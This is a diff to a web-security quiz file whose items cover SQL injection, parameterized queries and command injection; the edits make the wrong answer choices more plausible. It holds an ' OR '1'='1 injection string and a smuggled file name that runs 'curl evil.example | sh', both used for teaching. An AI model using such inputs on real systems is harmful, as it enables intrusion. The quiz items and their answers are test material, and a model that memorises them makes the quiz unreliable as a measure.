@@ -75,7 +75,7 @@
    "prompt": "What is wrong with this code?",
    "choices": [
     "User input is glued into the SQL text: SQL injection",
-    "A semicolon is missing at the end",
+    "The email is not encrypted before it reaches the table",
     "SELECT * is a bit slow",
     "Emails cannot be stored in SQL"
    ],
@@ -90,7 +90,7 @@
      "choices": [
       "The search text is glued into the SQL: injection",
       "LIKE cannot search inside text",
-      "The query should use SELECT * instead",
+      "The percent signs make the query match every row",
       "Nothing, it is safe"
      ],
      "code": {
@@ -122,7 +122,7 @@
     "The condition is always true: every user returns",
     "The page only shows an error message",
     "Nothing happens, the input is ignored",
-    "The current user is logged out"
+    "The query fails, because the quote breaks the SQL"
    ],
    "explain": "The query becomes WHERE email = '' OR '1'='1', which is true for every row.",
    "variants": [
@@ -140,7 +140,7 @@
      "prompt": "Why does  ' OR '1'='1  return every row when glued into a WHERE clause?",
      "choices": [
       "It makes the condition always true",
-      "It deletes the WHERE clause",
+      "It removes the WHERE clause entirely",
       "It logs in as the admin",
       "It sorts the table"
      ],
@@ -153,7 +153,7 @@
    "prompt": "What is the main fix for SQL injection?",
    "choices": [
     "Parameterized queries: values are sent apart from the SQL",
-    "Removing quotes from the input by hand",
+    "Escaping quotes by hand before the value is added to the SQL text",
     "Limiting the length of the input",
     "Hiding the error messages"
    ],
@@ -164,7 +164,7 @@
      "choices": [
       "Use parameterized queries everywhere",
       "Escape twice to be sure",
-      "Limit inputs to 20 characters",
+      "Limit each input to twenty characters",
       "Hide the error messages"
      ]
     },
@@ -173,7 +173,7 @@
      "choices": [
       "As data only, never as SQL code",
       "As part of the SQL text",
-      "As a comment",
+      "As SQL code, but with fewer rights",
       "As a table name"
      ],
      "explain": "With a parameterized query, the database receives the SQL and the values separately: the value is only data, never code."
@@ -239,7 +239,7 @@
    "choices": [
     "Command injection",
     "SQL injection",
-    "XSS",
+    "Cross-site scripting",
     "CSRF"
    ],
    "explain": "A name like x.png; curl evil.example | sh adds a second command. Use a list of arguments (subprocess.run with a list) and validate the name.",
@@ -249,7 +249,7 @@
      "choices": [
       "Command injection",
       "SQL injection",
-      "XSS",
+      "Cross-site scripting",
       "CSRF"
      ]
     },
@@ -272,7 +272,7 @@
     "All of it: forms, URL, headers, cookies, files",
     "Only the text typed in the forms",
     "Only what anonymous visitors send",
-    "Nothing that logged-in users send"
+    "Only the requests that do not come over HTTPS"
    ],
    "explain": "Logged-in users can be attackers too, and any part of a request can be forged. Validate and parameterize everywhere.",
    "variants": [
@@ -282,7 +282,7 @@
       "Cookies, headers, URL and form data",
       "Only the text of form fields",
       "Nothing once HTTPS is on",
-      "Only hidden fields"
+      "Only the fields visible on the page"
      ],
      "explain": "Everything in a request can be forged: cookies, headers, URL and form fields, hidden or not. HTTPS protects the trip, not the content."
     },
